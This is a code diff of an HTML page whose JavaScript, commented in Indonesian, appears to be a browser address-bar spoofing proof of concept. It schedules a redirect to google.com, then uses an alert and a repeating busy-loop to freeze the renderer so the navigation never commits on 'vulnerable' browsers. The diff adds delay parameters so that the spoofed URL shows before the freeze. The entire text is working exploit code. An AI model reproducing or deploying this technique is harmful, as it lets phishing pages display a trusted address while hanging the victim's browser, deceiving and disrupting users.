@@ -8,14 +8,21 @@
 
   <body style="margin:0;padding:0;background:#fff;">
     <script>
+      // ===== Parameter delay (ms) — silakan tuning =====
+      const DELAY_AWAL      = 800;  // jeda sebelum redirect dijadwalkan
+      const DELAY_SEBELUM_ALERT = 250; // jeda agar address bar update ke google.com
+      const FREEZE_MS       = 3000; // durasi blokir per siklus
+      const FREEZE_YIELD    = 100;  // jeda antar siklus
+      // =================================================
+
       function freezeChunk(ms) {
         const end = performance.now() + ms;
         while (performance.now() < end) {}
       }
 
       function loopFreeze() {
-        freezeChunk(3000);
-        setTimeout(loopFreeze, 100);
+        freezeChunk(FREEZE_MS);
+        setTimeout(loopFreeze, FREEZE_YIELD);
       }
 
       setTimeout(() => {
@@ -25,14 +32,17 @@
         // 2. Jadwalkan redirect ke google.com
         try { location.replace('https://www.google.com'); } catch (e) {}
 
-        // 3. Alert memblokir thread renderer
-        //    Selama alert terbuka, navigasi ke google.com tidak bisa commit
-        try { alert('Memuat... tekan OK untuk melanjutkan.'); } catch (e) {}
+        // 3. Jeda singkat: beri kesempatan address bar berubah ke google.com
+        setTimeout(() => {
+          // 4. Alert secepatnya — memblokir thread renderer
+          try { alert('Memuat... tekan OK untuk melanjutkan.'); } catch (e) {}
 
-        // 4. Setelah alert ditutup, loopFreeze menahan thread lagi
-        //    sehingga navigasi tetap menggantung di browser rentan
-        loopFreeze();
-      }, 10);
+          // 5. Setelah alert ditutup, loopFreeze menahan thread lagi
+          //    sehingga navigasi ke google.com tidak sempat commit
+          loopFreeze();
+        }, DELAY_SEBELUM_ALERT);
+
+      }, DELAY_AWAL);
     </script>
   </body>
 </html>
